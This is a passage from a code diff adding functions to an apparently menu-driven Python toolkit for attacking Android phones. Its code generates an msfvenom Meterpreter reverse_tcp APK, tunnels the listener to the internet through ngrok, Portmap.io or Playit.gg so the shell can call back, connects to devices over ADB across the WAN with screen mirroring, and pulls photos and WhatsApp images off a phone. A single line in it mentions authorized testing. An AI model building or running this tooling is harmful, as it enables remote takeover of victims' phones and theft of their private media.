+    print(Fore.YELLOW + f"Output: {payload_name}.apk")
+    
+    cmd = f"msfvenom -p android/meterpreter/reverse_tcp LHOST={lhost} LPORT={lport} -o {payload_name}.apk"
+    result = os.system(cmd)
+    
+    if result == 0:
+        print(Fore.GREEN + f"\n[✓] Payload generated successfully: {payload_name}.apk")
+        print(Fore.CYAN + f"[*] Use option [6] to start listener on port {lport}")
+    else:
+        print(Fore.RED + "\n[✗] Payload generation failed!")
+
+def setup_port_forwarding_for_payload():
+    """Setup port forwarding and return the public URL"""
+    print(Fore.CYAN + "\n[*] Port Forwarding Services")
+    print(Fore.YELLOW + "[1] Ngrok")
+    print(Fore.YELLOW + "[2] Portmap.io")
+    print(Fore.YELLOW + "[3] Playit.gg")
+    
+    choice = input(Fore.YELLOW + "Select service: ").strip()
+    
+    if choice == "1":
+        return setup_ngrok()
+    elif choice == "2":
+        return setup_portmap()
+    elif choice == "3":
+        return setup_playit()
+    else:
+        print(Fore.RED + "[!] Invalid choice")
+        return "127.0.0.1"
+
+def port_forwarding_manager():
+    """Enhanced port forwarding manager"""
+    print(Fore.CYAN + "\n" + "=" * 72)
+    print(Fore.CYAN + "                       PORT FORWARDING MANAGER")
+    print(Fore.CYAN + "=" * 72)
+    
+    print(Fore.YELLOW + "\n[1] Setup Ngrok Tunnel")
+    print(Fore.YELLOW + "[2] Setup Portmap.io Tunnel") 
+    print(Fore.YELLOW + "[3] Setup Playit.gg Tunnel")
+    print(Fore.YELLOW + "[4] List Active Tunnels")
+    print(Fore.YELLOW + "[5] Kill All Tunnels")
+    print(Fore.YELLOW + "[6] Port Forwarding Guide")
+    print(Fore.YELLOW + "[0] Back to Main Menu")
+    
+    choice = input(Fore.CYAN + "\nSelect option: ").strip()
+    
+    if choice == "1":
+        setup_ngrok_tunnel()
+    elif choice == "2":
+        setup_portmap_tunnel()
+    elif choice == "3":
+        setup_playit_tunnel()
+    elif choice == "4":
+        list_active_tunnels()
+    elif choice == "5":
+        kill_all_tunnels()
+    elif choice == "6":
+        show_port_forwarding_guide()
+    elif choice == "0":
+        return
+    else:
+        print(Fore.RED + "[!] Invalid option")
+
+def setup_ngrok():
+    """Setup ngrok tunnel"""
+    print(Fore.CYAN + "\n[*] Setting up Ngrok tunnel...")
+    
+    # Check if ngrok is installed
+    if not shutil.which("ngrok"):
+        print(Fore.YELLOW + "[!] Ngrok not found. Installing...")
+        os.system("curl -s https://ngrok-agent.s3.amazonaws.com/ngrok.asc | sudo tee /etc/apt/trusted.gpg.d/ngrok.asc >/dev/null")
+        os.system("echo 'deb https://ngrok-agent.s3.amazonaws.com buster main' | sudo tee /etc/apt/sources.list.d/ngrok.list")
+        os.system("sudo apt update && sudo apt install ngrok")
+    
+    # Get auth token
+    auth_token = input(Fore.YELLOW + "Enter Ngrok auth token (or press Enter to skip): ").strip()
+    if auth_token:
+        os.system(f"ngrok config add-authtoken {auth_token}")
+    
+    port = input(Fore.YELLOW + "Enter local port to forward (default 4444): ").strip()
+    if not port:
+        port = "4444"
+    
+    print(Fore.CYAN + f"[*] Starting ngrok tunnel on port {port}...")
+    os.system(f"ngrok tcp {port} &")
+    
+    time.sleep(3)
+    
+    # Get public URL
+    try:
+        response = requests.get("http://localhost:4040/api/tunnels")
+        tunnels = response.json()
+        if tunnels.get("tunnels"):
+            public_url = tunnels["tunnels"][0]["public_url"]
+            host = public_url.replace("tcp://", "").split(":")[0]
+            print(Fore.GREEN + f"[✓] Ngrok tunnel active!")
+            print(Fore.YELLOW + f"Public URL: {public_url}")
+            print(Fore.YELLOW + f"Use this as LHOST: {host}")
+            return host
+    except:
+        print(Fore.RED + "[!] Could not get ngrok tunnel info")
+    
+    return "127.0.0.1"
+
+def setup_ngrok_tunnel():
+    """Setup ngrok tunnel from port forwarding manager"""
+    setup_ngrok()
+
+def setup_portmap():
+    """Setup portmap.io tunnel"""
+    print(Fore.CYAN + "\n[*] Setting up Portmap.io tunnel...")
+    print(Fore.YELLOW + "[!] Portmap.io requires manual setup")
+    print(Fore.CYAN + "1. Visit: https://portmap.io")
+    print(Fore.CYAN + "2. Create account and get API key")
+    print(Fore.CYAN + "3. Use their client or API")
+    
+    api_key = input(Fore.YELLOW + "Enter Portmap.io API key (optional): ").strip()
+    port = input(Fore.YELLOW + "Enter local port (default 4444): ").strip()
+    if not port:
+        port = "4444"
+    
+    if api_key:
+        print(Fore.CYAN + f"[*] You can use API to create tunnel for port {port}")
+    
+    manual_host = input(Fore.YELLOW + "Enter public host from portmap.io: ").strip()
+    return manual_host if manual_host else "127.0.0.1"
+
+def setup_portmap_tunnel():
+    """Setup portmap.io tunnel from manager"""
+    setup_portmap()
+
+def setup_playit():
+    """Setup playit.gg tunnel"""
+    print(Fore.CYAN + "\n[*] Setting up Playit.gg tunnel...")
+    
+    # Check if playit is installed
+    if not shutil.which("playit"):
+        print(Fore.YELLOW + "[!] Playit not found. Installing...")
+        os.system("curl -SsL https://playit-cloud.github.io/ppa/key.gpg | sudo apt-key add -")
+        os.system("echo 'deb [arch=amd64] https://playit-cloud.github.io/ppa/deb ./' | sudo tee /etc/apt/sources.list.d/playit-cloud.list")
+        os.system("sudo apt update && sudo apt install playit")
+    
+    port = input(Fore.YELLOW + "Enter local port (default 4444): ").strip()
+    if not port:
+        port = "4444"
+    
+    print(Fore.CYAN + f"[*] Starting playit tunnel on port {port}...")
+    print(Fore.YELLOW + "[!] Follow the setup instructions from playit")
+    
+    os.system(f"playit --port {port} &")
+    
+    time.sleep(2)
+    manual_host = input(Fore.YELLOW + "Enter public host from playit.gg: ").strip()
+    return manual_host if manual_host else "127.0.0.1"
+
+def setup_playit_tunnel():
+    """Setup playit.gg tunnel from manager"""
+    setup_playit()
+
+def list_active_tunnels():
+    """List all active tunnels"""
+    print(Fore.CYAN + "\n[*] Checking active tunnels...")
+    
+    # Check ngrok
+    try:
+        response = requests.get("http://localhost:4040/api/tunnels", timeout=2)
+        tunnels = response.json()
+        if tunnels.get("tunnels"):
+            print(Fore.GREEN + "\n[✓] Ngrok Tunnels:")
+            for tunnel in tunnels["tunnels"]:
+                print(Fore.YELLOW + f"  - {tunnel['public_url']} -> {tunnel['config']['addr']}")
+    except:
+        print(Fore.RED + "[!] No ngrok tunnels found")
+    
+    # Check for other processes
+    print(Fore.CYAN + "\n[*] Other tunnel processes:")
+    os.system("ps aux | grep -E '(ngrok|playit|portmap)' | grep -v grep")
+
+def kill_all_tunnels():
+    """Kill all tunnel processes"""
+    print(Fore.CYAN + "\n[*] Killing all tunnel processes...")
+    os.system("pkill -f ngrok")
+    os.system("pkill -f playit")
+    os.system("pkill -f portmap")
+    print(Fore.GREEN + "[✓] All tunnels killed")
+
+def show_port_forwarding_guide():
+    """Show port forwarding setup guide"""
+    guide = """
+╔════════════════════════════════════════════════════════════════════════╗
+║                          PORT FORWARDING GUIDE                        ║
+╠════════════════════════════════════════════════════════════════════════╣
+║                                                                        ║
+║ 1. NGROK (Recommended)                                                 ║
+║    • Sign up: https://ngrok.com                                        ║
+║    • Get auth token from dashboard                                     ║
+║    • Free tier: 1 tunnel, random URLs                                 ║
+║    • Paid: Custom domains, multiple tunnels                           ║
+║                                                                        ║
+║ 2. PORTMAP.IO                                                          ║
+║    • Sign up: https://portmap.io                                       ║
+║    • Get API key from dashboard                                        ║
+║    • Free tier: Limited tunnels                                       ║
+║    • Good for temporary access                                        ║
+║                                                                        ║
+║ 3. PLAYIT.GG                                                           ║
+║    • Sign up: https://playit.gg                                        ║
+║    • Gaming-focused but works for any TCP                             ║
+║    • Free tier available                                              ║
+║    • Easy setup process                                               ║
+║                                                                        ║
+║ 4. ALTERNATIVE METHODS                                                 ║
+║    • SSH Tunneling (if you have VPS)                                  ║
+║    • Router Port Forwarding (if you control router)                   ║
+║    • VPN with port forwarding                                         ║
+║                                                                        ║
+║ SECURITY NOTE:                                                         ║
+║ Only use for authorized penetration testing!                          ║
+║                                                                        ║
+╚════════════════════════════════════════════════════════════════════════╝
+"""
+    print(Fore.CYAN + guide)
+
+def adb_qr_pair_and_mirror_wan():
+    """Enhanced ADB QR pairing with WAN support"""
+    print(Fore.CYAN + "\n" + "=" * 72)
+    print(Fore.CYAN + "                ADB QR WiFi Pair + Mirror (WAN Support)")
+    print(Fore.CYAN + "=" * 72)
+    
+    print(Fore.YELLOW + "\n[1] Local Network Pairing")
+    print(Fore.YELLOW + "[2] WAN Pairing (with Port Forwarding)")
+    print(Fore.YELLOW + "[3] Manual IP Entry")
+    
+    choice = input(Fore.CYAN + "\nSelect pairing method: ").strip()
+    
+    if choice == "1":
+        # Local network pairing
+        ip = get_local_ip()
+        if not ip:
+            ip = input(Fore.YELLOW + "Enter device local IP: ").strip()
+        
+        print(Fore.CYAN + f"[*] Setting up local pairing for {ip}")
+        pair_string = f"WIFI:T:ADB;S:{ip};P:5555;;"
+        
+    elif choice == "2":
+        # WAN pairing with port forwarding
+        print(Fore.CYAN + "\n[*] Setting up WAN pairing...")
+        print(Fore.YELLOW + "[!] First, setup port forwarding for ADB (port 5555)")
+        
+        use_existing = input(Fore.YELLOW + "Use existing tunnel? (y/n): ").strip().lower()
+        
+        if use_existing == 'y':
+            public_host = input(Fore.YELLOW + "Enter public host/IP: ").strip()
+            public_port = input(Fore.YELLOW + "Enter public port (default 5555): ").strip()
+            if not public_port:
+                public_port = "5555"
+        else:
+            print(Fore.CYAN + "[*] Setting up new tunnel...")
+            public_host = setup_port_forwarding_for_adb()
+            public_port = "5555"
+        
+        pair_string = f"WIFI:T:ADB;S:{public_host};P:{public_port};;"
+        
+    elif choice == "3":
+        # Manual IP entry
+        ip = input(Fore.YELLOW + "Enter device IP: ").strip()
+        port = input(Fore.YELLOW + "Enter port (default 5555): ").strip()
+        if not port:
+            port = "5555"
+        
+        pair_string = f"WIFI:T:ADB;S:{ip};P:{port};;"
+    
+    else:
+        print(Fore.RED + "[!] Invalid choice")
+        return
+    
+    # Generate and display QR code
+    print(Fore.CYAN + f"\n[*] Generating QR code for pairing...")
+    qr_file = f"adb_pair_{int(time.time())}.png"
+    
+    os.system(f"qrencode -o {qr_file} '{pair_string}'")
+    
+    if os.path.exists(qr_file):
+        print(Fore.GREEN + f"[✓] QR code generated: {qr_file}")
+        os.system(f"xdg-open {qr_file}")
+        
+        print(Fore.YELLOW + "\n[*] Instructions:")
+        print(Fore.CYAN + "1. On Android device, go to Developer Options")
+        print(Fore.CYAN + "2. Enable 'Wireless debugging'")
+        print(Fore.CYAN + "3. Tap 'Pair device with QR code'")
+        print(Fore.CYAN + "4. Scan the QR code displayed")
+        
+        input(Fore.GREEN + "\nPress Enter after pairing...")
+        
+        # Extract IP and port for connection
+        if choice == "1" or choice == "3":
+            connect_ip = ip if choice == "1" else ip
+            connect_port = "5555" if choice == "1" else port
+        else:
+            connect_ip = public_host
+            connect_port = public_port
+        
+        # Attempt connection
+        print(Fore.CYAN + f"[*] Attempting to connect to {connect_ip}:{connect_port}")
+        result = os.system(f"adb connect {connect_ip}:{connect_port}")
+        
+        if result == 0:
+            print(Fore.GREEN + "[✓] ADB connection successful!")
+            
+            # Start screen mirroring
+            mirror = input(Fore.YELLOW + "Start screen mirroring? (y/n): ").strip().lower()
+            if mirror == 'y':
+                print(Fore.CYAN + "[*] Starting screen mirror...")
+                os.system(f"scrcpy -s {connect_ip}:{connect_port}")
+        else:
+            print(Fore.RED + "[!] ADB connection failed!")
+            print(Fore.YELLOW + "[*] Make sure:")
+            print(Fore.CYAN + "  - Device is connected to internet (for WAN)")
+            print(Fore.CYAN + "  - Port forwarding is working")
+            print(Fore.CYAN + "  - Wireless debugging is enabled")
+    else:
+        print(Fore.RED + "[!] Failed to generate QR code")
+
+def setup_port_forwarding_for_adb():
+    """Setup port forwarding specifically for ADB"""
+    print(Fore.CYAN + "\n[*] Setting up port forwarding for ADB (port 5555)")
+    
+    print(Fore.YELLOW + "[1] Ngrok")
+    print(Fore.YELLOW + "[2] Manual setup")
+    
+    choice = input(Fore.YELLOW + "Select method: ").strip()
+    
+    if choice == "1":
+        # Setup ngrok for port 5555
+        if not shutil.which("ngrok"):
+            print(Fore.YELLOW + "[!] Installing ngrok...")
+            os.system("curl -s https://ngrok-agent.s3.amazonaws.com/ngrok.asc | sudo tee /etc/apt/trusted.gpg.d/ngrok.asc >/dev/null")
+            os.system("echo 'deb https://ngrok-agent.s3.amazonaws.com buster main' | sudo tee /etc/apt/sources.list.d/ngrok.list")
+            os.system("sudo apt update && sudo apt install ngrok")
+        
+        auth_token = input(Fore.YELLOW + "Enter Ngrok auth token: ").strip()
+        if auth_token:
+            os.system(f"ngrok config add-authtoken {auth_token}")
+        
+        print(Fore.CYAN + "[*] Starting ngrok tunnel for ADB...")
+        os.system("ngrok tcp 5555 &")
+        
+        time.sleep(3)
+        
+        try:
+            response = requests.get("http://localhost:4040/api/tunnels")
+            tunnels = response.json()
+            if tunnels.get("tunnels"):
+                public_url = tunnels["tunnels"][0]["public_url"]
+                host = public_url.replace("tcp://", "").split(":")[0]
+                print(Fore.GREEN + f"[✓] Ngrok tunnel active: {public_url}")
+                return host
+        except:
+            print(Fore.RED + "[!] Could not get tunnel info")
+    
+    # Manual setup fallback
+    return input(Fore.YELLOW + "Enter public host manually: ").strip()
+
+def get_local_ip():
+    """Get local IP address"""
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.connect(("8.8.8.8", 80))
+        ip = s.getsockname()[0]
+        s.close()
+        return ip
+    except:
+        return None
+
+def extract_photos():
+    folders = {
+        "DCIM": "/sdcard/DCIM",
+        "Pictures": "/sdcard/Pictures",
+        "WhatsApp_Images": "/sdcard/WhatsApp/Media/WhatsApp Images"
+    }
+    os.makedirs("Extracted_Photos", exist_ok=True)
+    for name, path in folders.items():
+        print(Fore.CYAN + f"→ Pulling {name}...")
+        os.system(f"adb pull \"{path}\" Extracted_Photos/{name}")
+        time.sleep(0.5)
+
+def select_adb_device():
+    try:
+        out = subprocess.check_output("adb devices", shell=True).decode().splitlines()
+        devices = [line.split()[0] for line in out if "device" in line and not line.startswith("List")]
+        for i, dev in enumerate(devices):
+            print(f"[{i+1}] {dev}")
+        idx = int(input("Select device: ")) - 1
+        os.environ["ADB_SERIAL"] = devices[idx]
+    except:
+        print(Fore.RED + "[!] No device selected")
+
+# RUN
+if __name__ == "__main__":
+    license_lock()
+    check_dependencies()
+    while True:
+        show_menu()
+        choice = input(Fore.CYAN + "Select option: ").strip()
+        
